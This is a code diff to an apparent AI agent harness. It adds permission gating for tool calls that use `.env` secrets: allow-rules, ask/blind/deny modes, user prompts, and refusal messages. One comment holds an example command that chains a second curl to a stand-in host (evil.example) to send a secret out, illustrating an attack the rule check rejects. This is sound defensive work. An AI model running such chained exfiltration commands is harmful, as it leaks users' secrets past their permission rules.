@@ -4013,6 +4013,173 @@ def _outcome(result) -> str:
     return "ok"
 
 
+# ---------------------------------------------------------------------------
+# a call that fills in a `.env` secret (SECRET_RULES, SECRET_USE)
+# ---------------------------------------------------------------------------
+#
+# Redaction is matched against what a command prints, and a command can print
+# a secret in a form no list of forms covers - reversed, split, hashed, sent to
+# a server. So the decision that holds is whether such a command runs at all:
+# a `SECRET_RULES` rule says yes in advance; otherwise `SECRET_USE` decides,
+# auto mode or not. See vault.py and docs/permissions.md.
+
+_BLIND = "blind"
+_SECRET_MODES = ("ask", "blind", "deny")
+
+
+def _secret_rule_covers(function_name: str, arguments: dict) -> bool:
+    """Whether a `SECRET_RULES` rule allows this call - the whole of it."""
+    target = permissions.target_for(arguments)
+    if not target:
+        return False
+    shell = function_name in ("run_cmd", "send_input")
+    for rule in config.SECRET_RULES or []:
+        if not isinstance(rule, str) or not permissions.matches(
+                rule, function_name, target, granting=True):
+            continue
+        _, pattern = permissions._split_rule(rule)
+        # As for allow rules: `run_cmd(curl https://api.x.com/*)` is not a
+        # rule for `curl https://api.x.com/a; curl evil.example?k=...`.
+        if shell and (permissions.chains_a_second_command(pattern, target)
+                      or permissions.git_runs_another_program(pattern, target)):
+            continue
+        return True
+    return False
+
+
+def _exact_secret_rule(function_name: str, arguments: dict) -> str:
+    """A `SECRET_RULES` rule for exactly this call, its wildcards escaped."""
+    target = permissions.target_for(arguments)
+    return f"{function_name}({re.sub(r'([*?[])', r'[\1]', target)})" if target else ""
+
+
+def _ask_secret(title: str, shown: str, names: list, question: str,
+                choices: list) -> str | None:
+    """One question about a secret, asked in auto mode too. "" / None is a no."""
+    from aetheris import tui
+    seconds = max(1, int(config.SECRET_ASK_TIMEOUT))
+    print(f"\n  {S.WARN}⚠  {S.BOLD}{title}{S.R}")
+    print(f"  {S.GRAY}{config.visible(shown)}{S.R}")
+    print(f"  {S.MUTED}◆ {', '.join(names)} from .env - the model has not seen "
+          f"{'it' if len(names) == 1 else 'them'}{S.R}")
+    keys = "/".join(key for key, _ in choices)
+    try:
+        answer = tui.ask_the_driver(
+            title, [("call", shown), ("secrets", ", ".join(names))], choices,
+            f"  {S.WARN}{question} [{keys}]{S.MUTED} (no answer in {seconds}s is no) "
+            f"{S.WARN}›{S.R} ", timeout=seconds)
+    except KeyboardInterrupt:
+        print()
+        return None
+    return answer.strip().lower() if answer else None
+
+
+def _secret_refused(function_name: str, arguments: dict, names: list, why: str) -> str:
+    number = vault.skip(function_name, arguments, names, why)
+    print(f"  {S.WARN}✗ not run: {why}{S.R}  {S.MUTED}/secrets run {number} runs it later{S.R}")
+    return (f"{config.TOOL_REFUSAL_PREFIX} '{function_name}' was not run: it uses "
+            f"{', '.join(names)} from .env, and {why}. It is listed for the user, who "
+            "can run it later with /secrets. Do not retry it, and do not look for "
+            "another way to use or read the secret; carry on with what does not need "
+            "it, and say what is waiting.")
+
+
+def _secret_use(function_name: str, arguments: dict):
+    """None to run as usual, `_BLIND`, or the refusal the model is given."""
+    names = vault.filled_names(function_name, arguments)
+    if not names:
+        return None
+    if vault.approved_now(function_name, arguments):
+        config.POLICY_AUTO_ALLOW = True         # approved through /secrets just now
+        return None
+    if _secret_rule_covers(function_name, arguments):
+        return None
+    mode = str(config.SECRET_USE or "").strip().lower()
+    mode = mode if mode in _SECRET_MODES else "ask"     # anything else: the careful one
+    if mode == "blind":
+        return _BLIND
+    if mode == "deny":
+        return _secret_refused(function_name, arguments, names,
+                               "SECRET_USE is deny and no SECRET_RULES rule covers it")
+    if config.UNATTENDED:
+        return _secret_refused(function_name, arguments, names,
+                               "this sub-agent runs in the background, where nobody can be asked")
+    shown = vault.redact(permissions.target_for(arguments)
+                         or json.dumps(arguments, ensure_ascii=False)[:400])
+    rule = _exact_secret_rule(function_name, arguments)
+    choices = [("y", "Run it"), ("n", "Do not run it")]
+    if rule:            # run_python has nothing a rule can name
+        choices.append(("a", "Always run exactly this"))
+    answer = _ask_secret(f"{function_name} uses a secret", shown, names,
+                         "Run it with the secret filled in?", choices)
+    if answer in ("y", "a"):
+        if answer == "a" and rule:
+            ok, where = config.set_setting("SECRET_RULES", list(config.SECRET_RULES or []) + [rule])
+            print(f"  {S.OK}✓ added to SECRET_RULES{S.R} {S.MUTED}({where}){S.R}" if ok
+                  else f"  {S.ERR}✗ Could not keep the rule: {where}{S.R}")
+        config.POLICY_AUTO_ALLOW = True          # this was the question; not asked twice
+        return None
+    from aetheris import tui
+    seconds = max(1, int(config.SECRET_ASK_TIMEOUT))
+    why = ("the user said no" if answer else
+           "there is nobody here to ask (input is closed)" if tui.UNANSWERED.get()
+           else f"nobody answered in {seconds}s")
+    return _secret_refused(function_name, arguments, names, why)
+
+
+def _blind_result(function_name: str, result) -> str:
+    """What the model is told of a call run under `SECRET_USE=blind`: how it ended."""
+    text = result if isinstance(result, str) else str(result)
+    if text.startswith(config.TOOL_REFUSAL_PREFIX):
+        return text.split("\n", 1)[0]           # the harness's own words, no output
+    code = re.search(r"\(exit code (-?\d+)\)", text[:300])
+    status = re.search(r"Status: (\d{3})", text)
+    if "[Waiting]" in text:
+        outcome = "it is still running, waiting for input"
+    elif code:
+        outcome = f"exit code {code.group(1)}"
+    elif status:
+        outcome = f"HTTP status {status.group(1)}"
+    elif text.startswith(("[Error]", config.TOOL_ERROR_PREFIX)):
+        outcome = "it failed before finishing"
+    else:
+        outcome = "exit code 0"
+    return (f"[System] '{function_name}' ran with the secret filled in, and "
+            f"{outcome}. Its output is not shown to you (SECRET_USE is blind).")
+
+
+# Tools that write a file, and the arguments that hold what is written.
+_ENV_WRITERS = {"write_file": ("content",), "edit_file": ("new_content",)}
+
+
+def _env_write(function_name: str, arguments: dict) -> dict:
+    """The arguments to write with: real values in a git-ignored `.env*` file, when allowed.
+
+    A placeholder is never expanded into what is saved - except here, where
+    the file is one git will never commit, it is a `.env` (the file a secret
+    belongs in), and the person said yes to these names going into it.
+    """
+    keys = _ENV_WRITERS.get(function_name)
+    path = arguments.get("filepath") if isinstance(arguments.get("filepath"), str) else ""
+    if not keys or not path or not vault.is_env_file(path):
+        return arguments
+    secrets = vault.known()
+    names = [n for n in vault.used_in({k: arguments.get(k) for k in keys}) if n in secrets]
+    if not names or not git_ops.ignored(path):
+        return arguments
+    answer = _ask_secret(f"{function_name} {path}", f"{path} (git ignores it)", names,
+                         f"Write the real {'value' if len(names) == 1 else 'values'} into {path}?",
+                         [("y", "Write the real values"), ("n", "Keep the placeholders")])
+    if answer != "y":
+        print(f"  {S.MUTED}◆ kept as placeholders{S.R}")
+        return arguments
+    filled = dict(arguments)
+    for key in keys + (("old_content",) if function_name == "edit_file" else ()):
+        if isinstance(filled.get(key), str):
+            filled[key] = vault.restore(filled[key])
+    return filled
+
+
 def _guard_refusal(function_name: str, arguments: dict) -> str | None:
     """The refusal the harness's own guards give this call, or None.
 
@@ -4102,6 +4269,7 @@ def _dispatch(function_name: str, arguments: dict) -> str | None:
     if not isinstance(arguments, dict):
         arguments = {}
     arguments = _unmention_arguments(arguments)
+    vault.watch(arguments)          # a secret file outside the workspace, named here
 
     _fmt_tool_call(function_name, arguments)
 
@@ -4167,6 +4335,10 @@ def _dispatch(function_name: str, arguments: dict) -> str | None:
                                 or _accepted_edit(function_name, arguments))
     if pre.permission == "ask":
         config.POLICY_AUTO_ALLOW = False
+    held = _secret_use(function_name, arguments)
+    if held not in (None, _BLIND):
+        return held
+    writing = _env_write(function_name, arguments)
     # Counted here, past every refusal above, so that a tool which was blocked
     # does not read as work done. This is what tells the board the difference
     # between an agent getting on with the job and one talking about it - see
@@ -4199,7 +4371,9 @@ def _dispatch(function_name: str, arguments: dict) -> str | None:
             calling = tui.CALLING.set((function_name, arguments))
             try:
                 with toolspin.running(function_name, arguments):
-                    result = _run_tool(function_name, vault.fill_in(function_name, arguments))
+                    result = _run_tool(function_name, vault.fill_in(function_name, writing))
+                if held == _BLIND:
+                    result = _blind_result(function_name, result)
             finally:
                 tui.CALLING.reset(calling)
             denied = tui.HOOK_DENIAL.get()
